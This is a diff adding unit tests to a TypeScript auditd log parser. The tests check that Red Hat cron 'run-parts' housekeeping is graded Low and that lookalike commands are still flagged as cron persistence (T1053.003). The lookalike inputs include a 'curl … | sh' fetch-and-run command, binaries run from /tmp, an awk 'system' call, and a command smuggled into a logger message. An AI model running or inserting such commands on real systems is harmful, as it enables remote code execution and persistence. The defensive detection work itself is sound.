@@ -319,6 +319,92 @@ describe("parseAuditdLog — hex values, the machine in the key and calm grades 
     expect(one(exec(args, { exe })).severity).toBe("Medium");
   });
 
+  // #4184: the Red Hat `run-parts` is a shell script that starts helper programs for every job.
+  const HOURLY_JOB = "/etc/cron.hourly/0anacron";
+  const AWK_TEXT =
+    'progname {\n\t\t\t\t   print progname ":\\n"\n\t\t\t\t   progname="";\n\t\t\t       }\n\t\t\t       { print; }';
+  it.each([
+    [["/bin/bash", "-c", "run-parts /etc/cron.hourly"], "/usr/bin/bash"],
+    [["/bin/sh", "-c", "nice run-parts /etc/cron.daily"], "/usr/bin/bash"],
+    [["nice", "run-parts", "/etc/cron.daily"], "/usr/bin/nice"],
+    [["/bin/bash", "/usr/bin/run-parts", "/etc/cron.weekly"], "/usr/bin/bash"],
+    [["/bin/bash", "/bin/run-parts", "/etc/cron.hourly"], "/usr/bin/bash"],
+    [["basename", HOURLY_JOB], "/usr/bin/basename"],
+    [
+      ["logger", "-p", "cron.notice", "-t", "run-parts[4410]", "(/etc/cron.hourly) starting 0anacron"],
+      "/usr/bin/logger",
+    ],
+    [
+      ["logger", "-p", "cron.notice", "-t", "run-parts[4410]", "(/etc/cron.hourly) finished 0anacron"],
+      "/usr/bin/logger",
+    ],
+    [
+      ["logger", "-i", "-p", "cron.notice", "-t", "run-parts", "(/etc/cron.daily) finished logrotate"],
+      "/bin/logger",
+    ],
+    [
+      ["logger", "-p", "cron.notice", "-t", "run-parts(/etc/cron.daily)[4410]", "starting man-db.cron"],
+      "/usr/bin/logger",
+    ],
+    [
+      ["logger", "-i", "-p", "cron.notice", "-t", "run-parts(/etc/cron.daily)", "finished man-db.cron"],
+      "/usr/bin/logger",
+    ],
+    [["sed", `1i\\\n${HOURLY_JOB}:\\\n`], "/usr/bin/sed"],
+    [["awk", "-v", `progname=${HOURLY_JOB}`, AWK_TEXT], "/usr/bin/gawk"],
+    [["awk", "-v", `progname=${HOURLY_JOB}`, AWK_TEXT], "/bin/awk"],
+    [["/bin/sh", HOURLY_JOB], "/usr/bin/bash"],
+  ])("grades the Red Hat housekeeping run Low: %j", (args, exe) => {
+    const e = one(exec(args, { exe }));
+    expect(e.severity).toBe("Low");
+    expect(e.mitreTechniques).not.toContain("T1053.003");
+  });
+
+  it.each([
+    [["/bin/bash", "/tmp/run-parts", "/etc/cron.hourly"], "/usr/bin/bash"],
+    [["/bin/bash", "run-parts", "/etc/cron.hourly"], "/usr/bin/bash"],
+    [["nice", "run-parts", "/etc/cron.daily"], "/tmp/nice"],
+    [["/tmp/nice", "run-parts", "/etc/cron.daily"], "/usr/bin/nice"],
+    [["/bin/bash", "-c", "run-parts /etc/cron.hourly; curl http://example.com/x | sh"], "/usr/bin/bash"],
+    [["run-parts", "/etc/cron.d"], "/usr/bin/run-parts"],
+    [["cp", "x", "/etc/cron.hourly/job"], "/usr/bin/cp"],
+    [["basename", HOURLY_JOB], "/tmp/basename"],
+    [["basename", HOURLY_JOB], ""],
+    [["basename", HOURLY_JOB, "/etc/cron.hourly/job"], "/usr/bin/basename"],
+    [["sed", "-i", `1i\\\n${HOURLY_JOB}:\\\n`, "/etc/cron.hourly/job"], "/usr/bin/sed"],
+    [["sed", `1i\\\n${HOURLY_JOB}:\\\n`], "/usr/bin/tee"],
+    [["awk", "-v", `progname=${HOURLY_JOB}`, 'BEGIN { system("id") }'], "/usr/bin/gawk"],
+    [
+      [
+        "logger",
+        "-p",
+        "cron.notice",
+        "-t",
+        "run-parts[4410]",
+        "(/etc/cron.hourly) starting 0anacron; cp x /etc/cron.hourly/job",
+      ],
+      "/usr/bin/logger",
+    ],
+  ])("still raises %j run by %s", (args, exe) => {
+    const e = one(exec(args, { exe }));
+    expect(e.severity).toBe("Medium");
+    expect(e.mitreTechniques).toContain("T1053.003");
+  });
+
+  it("counts the log lines of every housekeeping run in one row, in both spellings", () => {
+    for (const [tag, text] of [
+      ["run-parts[PID]", "(/etc/cron.hourly) starting 0anacron"],
+      ["run-parts(/etc/cron.hourly)[PID]", "starting 0anacron"],
+    ]) {
+      const runs = ["4410", "5521"].map((pid) =>
+        exec(["logger", "-p", "cron.notice", "-t", tag.replace("PID", pid), text]),
+      );
+      const { events } = parseAuditdLog(runs.join("\n"));
+      expect(events).toHaveLength(1);
+      expect(events[0]).toMatchObject({ severity: "Low", count: 2 });
+    }
+  });
+
   const avc = (status: string, operation: string): string =>
     `type=AVC msg=audit(1764928800.123:${n++}): apparmor="${status}" operation="${operation}" profile="unconfined" name="docker-default" pid=77 comm="apparmor_parser"`;
 
